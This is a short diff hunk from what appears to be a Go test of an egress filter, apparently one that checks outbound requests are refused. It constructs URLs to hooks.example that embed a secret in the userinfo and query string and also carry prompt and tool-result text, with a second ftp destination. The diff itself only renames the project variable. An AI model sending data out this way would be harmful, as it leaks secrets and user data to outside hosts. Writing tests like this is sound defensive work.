@@ -46,7 +46,7 @@ func triggerEgressMain(ctx context.Context, env Env) ([]string, error) {
 		egress.WithResolver(journeyResolver{}), egress.WithRefusalObserver(observe))
 	planted := "https://" + url.UserPassword(m.Secret, m.SecretText()).String() + "@hooks.example/" +
 		url.PathEscape(m.PromptText()) + "?token=" + url.QueryEscape(m.SecretText()) + "#" + url.QueryEscape(m.ToolResultText())
-	ctx = egress.WithProject(ctx, fixtureProject)
+	ctx = egress.WithProject(ctx, Project)
 	for _, destination := range []string{
 		planted,
 		"ftp://hooks.example/" + url.PathEscape(m.ToolResultText()),
